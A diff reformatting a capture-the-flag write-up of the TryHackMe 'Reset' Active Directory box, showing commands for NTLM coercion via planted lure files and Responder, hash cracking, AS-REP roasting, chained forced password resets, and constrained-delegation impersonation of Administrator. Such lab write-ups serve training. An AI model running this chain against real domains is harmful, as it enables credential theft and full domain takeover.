@@ -1,8 +1,21 @@
+---
+description: An Insane Active Directory Box acc to Tryhackme
+tags:
+  - active-directory
+  - constrained-delegation
+  - forcepasswordchange
+  - generic-all
+  - generic-write
+  - ntlm-coercion
+---
+
 # Reset
 
-# Enumeration
+{% embed url="https://tryhackme.com/room/resetui" %}
 
-## Rustscan
+## Enumeration
+
+### Rustscan
 
 ```
 rustscan -a 10.49.189.100 -- -sCV -Pn -oA Nmap
@@ -175,9 +188,9 @@ Host script results:
 |_clock-skew: mean: 0s, deviation: 0s, median: 0s
 ```
 
-Services : `WMI, LDAP, SMB, RDP, WINRM` 
+Services : `WMI, LDAP, SMB, RDP, WINRM`
 
-# Shares Enumeration
+## Shares Enumeration
 
 ```
 nxc smb 10.49.189.100 -u '' -p '' --shares
@@ -209,7 +222,7 @@ SMB         10.49.189.100   445    HAYSTACK         NETLOGON                    
 SMB         10.49.189.100   445    HAYSTACK         SYSVOL                          Logon server share
 ```
 
-- Now i downloaded everything from `SMB`
+* Now i downloaded everything from `SMB`
 
 ```
 nxc smb 10.49.189.100 -u 'Guest' -p '' -M spider_plus -o DOWNLOAD_FLAG=True OUTPUT_FOLDER=SMB/
@@ -220,9 +233,9 @@ nxc smb 10.49.189.100 -u 'Guest' -p '' -M spider_plus -o DOWNLOAD_FLAG=True OUTP
 cm15qlz4.ch1.pdf  iiqsjim4.h05.pdf  wbnmjycv.gw1.txt
 ```
 
-![image.png](Reset/image.png)
+![contents of wbnmjycv.gw1.txt](<../.gitbook/assets/image (27).png>)
 
-- The password works for `Lily_Oneill`
+* The password works for `Lily_Oneill`
 
 ```
 └─# nxc smb 10.49.189.100 -u ../users.txt -p 'ResetMe123!' --continue-on-success
@@ -271,9 +284,9 @@ SMB         10.49.189.100   445    HAYSTACK         [-] thm.corp\RAQUEL_BENSON:R
 SMB         10.49.189.100   445    HAYSTACK         [-] thm.corp\AUTOMATE:ResetMe123! STATUS_LOGON_FAILURE
 ```
 
-# Access as automate
+## Access as automate
 
-- Since we found we have `write` permission over the share `Data` we could try `NTLM Coercion`
+* Since we found we have `write` permission over the share `Data` we could try `NTLM Coercion`
 
 ```
 ntlm_theft --server 192.168.165.77 -f '@' -g all
@@ -309,7 +322,7 @@ Created: @/@.bat (BROWSE TO FOLDER)
 Generation Complete.
 ```
 
-## NTLM Coercion
+### NTLM Coercion
 
 ```
 smbclient //10.49.189.100/Data -U 'Guest%'
@@ -388,9 +401,7 @@ smb: \onboarding\> exit
 responder -I tun0 -dPv
 ```
 
-![Responder capturing hash](Reset/image%201.png)
-
-Responder capturing hash
+![Responder capturing hash](<../.gitbook/assets/image 1 (16).png>)
 
 ```
 hashcat -m 5600 ntlm_2.hash /usr/share/wordlists/rockyou.txt -O
@@ -428,19 +439,17 @@ Started: Wed Dec 30 23:30:25 2026
 Stopped: Wed Dec 30 23:30:26 2026
 ```
 
-- Since i already cracked it so we can use `--show` to show the cracked `pasword`
+* Since i already cracked it so we can use `--show` to show the cracked `pasword`
 
 ```
  hashcat -m 5600 ntlm_2.hash /usr/share/wordlists/rockyou.txt --show
 ```
 
-![cracked hash in hashcat potfile](Reset/image%202.png)
+![cracked hash in hashcat potfile](<../.gitbook/assets/image 2 (15).png>)
 
-cracked hash in hashcat potfile
+### User.txt
 
-## User.txt
-
-- I ran `nxcspray` with the creds of `automate`
+* I ran `nxcspray` with the creds of `automate`
 
 ```
 └─# nxcspray winrm,smb,rdp 10.49.189.100 -u automate -p <REDACTED>
@@ -458,7 +467,7 @@ RDP         10.49.189.100   3389   HAYSTACK         [*] Windows 10 or Windows Se
 RDP         10.49.189.100   3389   HAYSTACK         [+] thm.corp\automate:<REDACTED>
 ```
 
-- We can authenticate with `winrm`
+* We can authenticate with `winrm`
 
 ```
 evil-winrm -i 10.49.189.100 -u automate -p <REDACTED>
@@ -477,7 +486,7 @@ Info: Connection successful
 *Evil-WinRM* PS C:\Users\automate\Documents> exit
 ```
 
-# Username Enumeration
+## Username Enumeration
 
 ```
 nxc smb 10.49.189.100 -u '' -p '' --users
@@ -585,19 +594,17 @@ SMB         10.49.189.100   445    HAYSTACK         1156: THM\AUTOMATE (SidTypeU
 └─# rm temp2.txt temp.txt
 ```
 
-- I ran `impacket-GetNPUsers` to get `asrep` hashes
+* I ran `impacket-GetNPUsers` to get `asrep` hashes
 
 ```
 impacket-GetNPUsers thm.corp/'':'' -dc-ip 10.49.189.100 -usersfile users.txt -format hashcat
 ```
 
-![finding asreproastable users](Reset/image%203.png)
+![finding asreproastable users](<../.gitbook/assets/image 3 (13).png>)
 
-finding asreproastable users
+## Access as TABATHA\_BRITT
 
-# Access as TABATHA_BRITT
-
-- I only able to crack one hash from those asrep hashes
+* I only able to crack one hash from those asrep hashes
 
 ```
 hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt -O
@@ -676,9 +683,9 @@ Started: Wed Dec 30 22:36:07 2026
 Stopped: Wed Dec 30 22:36:08 2026
 ```
 
-[https://github.com/NTHSec/nxcspray](https://github.com/NTHSec/nxcspray)
+{% embed url="https://github.com/NTHSec/nxcspray" %}
 
-- I used `nxcspray` to enumerate services with the `creds` of `TABATHA_BRITT`
+* I used `nxcspray` to enumerate services with the `creds` of `TABATHA_BRITT`
 
 ```
 └─# nxcspray winrm,smb,rdp 10.49.189.100 -u TABATHA_BRITT -p "<REDACTED>"
@@ -696,17 +703,17 @@ RDP         10.49.189.100   3389   HAYSTACK         [*] Windows 10 or Windows Se
 RDP         10.49.189.100   3389   HAYSTACK         [+] thm.corp\TABATHA_BRITT:<REDACTED> (Pwn3d!)
 ```
 
-- We found that we `rdp` into the system
+* We found that we `rdp` into the system
 
 ```
 xfreerdp3 /v:10.49.189.100 /u:TABATHA_BRITT /p:"<REDACTED>"
 ```
 
-- I didn’t find anything useful from the `machine`
+* I didn’t find anything useful from the `machine`
 
-## Bloodhound Enumeration
+### Bloodhound Enumeration
 
-- I used creds of `TABATHA_BRITT` to download bloodhound data
+* I used creds of `TABATHA_BRITT` to download bloodhound data
 
 ```
 nxc ldap 10.49.189.100 -u TABATHA_BRITT -p "<REDACTED>" --bloodhound -c all --dns-server 10.49.189.100 -d thm.corp
@@ -726,14 +733,14 @@ LDAP        10.49.189.100   389    HAYSTACK         Compressing output into /roo
 mv /root/.nxc/logs/HAYSTACK_10.49.189.100_2026-12-30_230420_bloodhound.zip .
 ```
 
-![TABATHA_BRITT has GenericAll permissions over two users SHAWNA_BRAY and RAQUEL_BENSON](Reset/image%204.png)
+![TABATHA\_BRITT has GenericAll permissions over two users SHAWNA\_BRAY and RAQUEL\_BENSON](<../.gitbook/assets/image 4 (11).png>)
 
-TABATHA_BRITT has GenericAll permissions over two users SHAWNA_BRAY and RAQUEL_BENSON
+* We see that `TABATHA_BRITT` has `GenericAll` permissions over two users
 
-- We see that `TABATHA_BRITT` has `GenericAll` permissions over two users
-1. SHAWNA_BRAY
-2. RAQUEL_BENSON
-- I used `bloody-ad` to change their passwords using `TABATHA_BRITT` creds
+1. SHAWNA\_BRAY
+2. RAQUEL\_BENSON
+
+* I used `bloody-ad` to change their passwords using `TABATHA_BRITT` creds
 
 ```
 bloodyad --host 10.49.189.100 -u TABATHA_BRITT -p "<REDACTED>" set password SHAWNA_BRAY 'P@$$word!'
@@ -753,12 +760,10 @@ bloodyad --host 10.49.189.100 -u TABATHA_BRITT -p "<REDACTED>" set password RAQU
 [+] Password changed successfully!
 ```
 
-- `SHAWNA_BRAY` has `ForceChangePassword` over `CRUZ_HALL`
-- I use `bloody-ad` to change `CRUZ_HALL` password `SHAWNA_BRAY` creds
+* `SHAWNA_BRAY` has `ForceChangePassword` over `CRUZ_HALL`
+* I use `bloody-ad` to change `CRUZ_HALL` password `SHAWNA_BRAY` creds
 
-![SHAWNA_BRAY has ForceChangePassword over CRUZ_HALL](Reset/image%205.png)
-
-SHAWNA_BRAY has ForceChangePassword over CRUZ_HALL
+![SHAWNA\_BRAY has ForceChangePassword over CRUZ\_HALL](<../.gitbook/assets/image 5 (11).png>)
 
 ```
 bloodyad --host 10.49.189.100 -u SHAWNA_BRAY -p 'P@$$word!' set password CRUZ_HALL 'P@$$word!'
@@ -769,13 +774,13 @@ bloodyad --host 10.49.189.100 -u SHAWNA_BRAY -p 'P@$$word!' set password CRUZ_HA
 [+] Password changed successfully!
 ```
 
-- The user `CRUZ_HALL` has `GenericWrite` permissions over `DARLA_WINTERS`
+* The user `CRUZ_HALL` has `GenericWrite` permissions over `DARLA_WINTERS`
 
-![CRUZ_HALL has GenericWrite permissions over DARLA_WINTERS](Reset/image%206.png)
+![CRUZ\_HALL has GenericWrite permissions over DARLA\_WINTERS](<../.gitbook/assets/image 6 (8).png>)
 
-CRUZ_HALL has GenericWrite permissions over DARLA_WINTERS
+CRUZ\_HALL has GenericWrite permissions over DARLA\_WINTERS
 
-- I use `bloody-ad` again to change `DARLA_WINTERS` password using creds of `CRUZ_HALL`
+* I use `bloody-ad` again to change `DARLA_WINTERS` password using creds of `CRUZ_HALL`
 
 ```
 └─# bloodyad --host 10.49.189.100 -u CRUZ_HALL -p 'P@$$word!' set password DARLA_WINTERS 'P@$$word!'
@@ -786,18 +791,17 @@ CRUZ_HALL has GenericWrite permissions over DARLA_WINTERS
 [+] Password changed successfully!
 ```
 
-- The user `DARLA_WINTERS` can delegate to `cifs` service which is `SMB` to the machine `Haystack.thm.corp` which is the `DC`
+* The user `DARLA_WINTERS` can delegate to `cifs` service which is `SMB` to the machine `Haystack.thm.corp` which is the `DC`
 
-![DARLA_WINTERS Bloodhound description](Reset/image%207.png)
+![DARLA\_WINTERS Bloodhound description](<../.gitbook/assets/image 7 (6).png>)
 
-DARLA_WINTERS Bloodhound description
+## Access as Administrator
 
-# Access as Administrator
+* Since we have `constrained delegation` with the user `DARLA_WINTERS` we can `impersonate` administrator over the service `cifs/HayStack.thm.corp`
 
-- Since we have `constrained delegation` with the user `DARLA_WINTERS` we can `impersonate` administrator over the service `cifs/HayStack.thm.corp`
-
-> Note : Never use the first field as the spn name `cifs/HayStack.thm.corp/thm.corp` this is wrong and gives errors in ccache and in wmiexec etc;
-> 
+{% hint style="info" %}
+Never use the first field as the spn name `cifs/HayStack.thm.corp/thm.corp` this is wrong and gives errors in ccache and in wmiexec etc;
+{% endhint %}
 
 ```
 impacket-getST -impersonate Administrator -spn cifs/HayStack.thm.corp thm.corp/DARLA_WINTERS
@@ -820,7 +824,7 @@ Password:
 export KRB5CCNAME=Administrator@cifs_HayStack.thm.corp@THM.CORP.ccache
 ```
 
-## Root.txt
+### Root.txt
 
 ```
 impacket-wmiexec -k -no-pass -target-ip 10.49.189.100 Administrator@HayStack.thm.corp
